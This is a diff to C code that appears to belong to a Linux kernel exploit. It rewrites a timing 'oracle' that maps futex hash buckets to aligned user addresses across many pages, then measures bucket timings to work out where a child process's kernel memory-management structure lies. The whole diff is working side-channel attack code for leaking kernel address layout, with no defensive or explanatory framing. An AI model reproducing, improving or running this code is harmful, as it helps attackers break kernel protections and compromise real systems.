@@ -143,12 +143,31 @@ static pid_t oracle_spawn(struct oshm *sh, int nthreads) {
     for (;;) pause();
 }
 
-static uint64_t oracle_find(uint64_t bucket) {
-    for (uint64_t off = 0; off < 4096; off++) {
-        uint64_t a = g_hpage + off;
-        if (ks_hash(g_hmm, a) == bucket) return a;
+#define O_BUCKETS       2048
+static uint64_t g_baddr[O_BUCKETS];
+static uint8_t g_bhave[O_BUCKETS];
+
+/* Precompute one mapped, 4-byte-aligned address in H's mm for every futex
+ * hash bucket.  get_futex_key() rejects unaligned uaddr with -EINVAL, and a
+ * single page only offers 1024 aligned offsets, so we sweep several pages. */
+static void oracle_build_table(void) {
+    memset(g_bhave, 0, sizeof g_bhave);
+    uint64_t base = (uint64_t)(uintptr_t)g_arena;
+    int found = 0;
+    for (int p = 1; p <= 256 && found < O_BUCKETS; p++) {
+        uint64_t pg = base + (uint64_t)p * 4096;
+        g_arena[(size_t)p * 4096] = 1; /* touch page */
+        for (uint64_t off = 0; off < 4096; off += 4) {
+            uint64_t a = pg + off;
+            uint32_t b = ks_hash(g_hmm, a) & HASH_MASK;
+            if (!g_bhave[b]) { g_bhave[b] = 1; g_baddr[b] = a; found++; }
+        }
     }
-    return 0;
+}
+
+static uint64_t oracle_find(uint64_t bucket) {
+    uint32_t b = (uint32_t)bucket & HASH_MASK;
+    return g_bhave[b] ? g_baddr[b] : 0;
 }
 
 /* runs inside H: is the pile-holding child's mm inside page S? */
@@ -166,13 +185,13 @@ static int oracle_measure_core(uint64_t S, int *hit_j, uint64_t *fast_ns,
     }
     uint64_t tf = ~0ull;
     int nb = 0;
-    for (uint64_t off = 0; off < 4096 && nb < 6; off++) {
-        uint32_t b = ks_hash(g_hmm, g_hpage + off);
+    for (uint32_t b = 0; b < O_BUCKETS && nb < 6; b++) {
+        if (!g_bhave[b]) continue;
         int clash = 0;
         for (unsigned j = 0; j < MM_OBJS; j++)
             if (B1[j] == b || B2[j] == b) { clash = 1; break; }
         if (clash) continue;
-        uint64_t v = ks_measure((uint32_t *)(g_hpage + off));
+        uint64_t v = ks_measure((uint32_t *)g_baddr[b]);
         if (v < tf) tf = v;
         nb++;
     }
@@ -214,6 +233,7 @@ static void helper_main(struct hshm *h) {
     if (g_arena) {
         g_hpage = ((uint64_t)(uintptr_t)g_arena) + 4096;
         g_arena[4096] = 1;
+        oracle_build_table();
     }
     h->mm = lo.mm;
     h->model_ok = lo.model_ok;
